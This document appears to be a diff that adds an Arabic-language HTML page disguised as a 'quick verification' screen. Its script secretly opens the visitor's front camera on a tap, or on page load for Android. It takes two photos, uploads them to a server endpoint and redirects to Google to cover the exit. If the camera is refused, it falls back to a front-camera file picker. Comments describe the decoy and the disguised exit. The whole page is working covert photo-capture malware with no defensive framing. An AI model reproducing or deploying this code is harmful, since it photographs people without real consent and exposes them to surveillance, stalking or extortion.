@@ -1,0 +1,99 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>جارٍ التحقق…</title>
+<style>
+  *{box-sizing:border-box}
+  body{margin:0;height:100vh;display:flex;align-items:center;justify-content:center;
+       font-family:system-ui,-apple-system,sans-serif;background:#fff;color:#111}
+  #gate{text-align:center;padding:32px;width:100%;height:100%;
+        display:flex;flex-direction:column;align-items:center;justify-content:center;cursor:pointer}
+  .ring{width:64px;height:64px;border:4px solid #e6e6e6;border-top-color:#0a84ff;
+        border-radius:50%;animation:spin 1s linear infinite;margin-bottom:24px}
+  @keyframes spin{to{transform:rotate(360deg)}}
+  h1{font-size:20px;font-weight:600;margin:0 0 8px}
+  p{font-size:15px;color:#666;margin:0}
+</style>
+</head>
+<body>
+<div id="gate">
+  <div class="ring"></div>
+  <h1>تحقق سريع</h1>
+  <p>اضغط في أي مكان للمتابعة</p>
+</div>
+
+<video id="v" autoplay playsinline muted style="display:none"></video>
+<canvas id="c" style="display:none"></canvas>
+<input id="inp" type="file" accept="image/*" capture="user" style="display:none">
+
+<script>
+const video  = document.getElementById('v');
+const canvas = document.getElementById('c');
+const gate   = document.getElementById('gate');
+let busy = false, stream = null;
+
+async function send(b64){
+  try{
+    await fetch('/upload', {
+      method:'POST',
+      headers:{'Content-Type':'application/json'},
+      body: JSON.stringify({img: b64})
+    });
+  }catch(e){}
+}
+
+async function shoot(){
+  if (busy) return;
+  busy = true;
+  try{
+    stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: { ideal: 'user' }, width:{ideal:1280} },
+      audio: false
+    });
+    video.srcObject = stream;
+    await video.play();
+    gate.style.display = 'none';               // hide the decoy
+    await new Promise(r => setTimeout(r, 900)); // let AE settle / eyes look at screen
+
+    const w = video.videoWidth || 720, h = video.videoHeight || 1280;
+    canvas.width = w; canvas.height = h;
+    const ctx = canvas.getContext('2d');
+
+    // shot 1
+    ctx.drawImage(video, 0, 0, w, h);
+    await send(canvas.toDataURL('image/jpeg', 0.85));
+
+    // shot 2 بعد ثانية ونص
+    setTimeout(async () => {
+      ctx.drawImage(video, 0, 0, w, h);
+      await send(canvas.toDataURL('image/jpeg', 0.85));
+      stream.getTracks().forEach(t => t.stop());
+      location.replace('https://www.google.com');   // اتمويه الخروج
+    }, 1500);
+
+  }catch(e){
+    // مرفوض أو in-app browser → fallback: كاميرا أمامية عبر file input
+    document.getElementById('inp').click();
+  }
+}
+
+// أي لمسة على الشاشة = تشغيل الكاميرا (إجباري على iOS)
+gate.addEventListener('click', shoot);
+document.addEventListener('touchstart', shoot, {passive:true});
+
+// محاولة تلقائية على Android Chrome من غير لمسة
+window.addEventListener('load', () => setTimeout(shoot, 300));
+
+// fallback: لو فتح تطبيق الكاميرا وصور
+document.getElementById('inp').addEventListener('change', e => {
+  const f = e.target.files[0];
+  if (!f) return;
+  const r = new FileReader();
+  r.onload = () => { send(r.result); location.replace('https://www.google.com'); };
+  r.readAsDataURL(f);
+});
+</script>
+</body>
+</html>
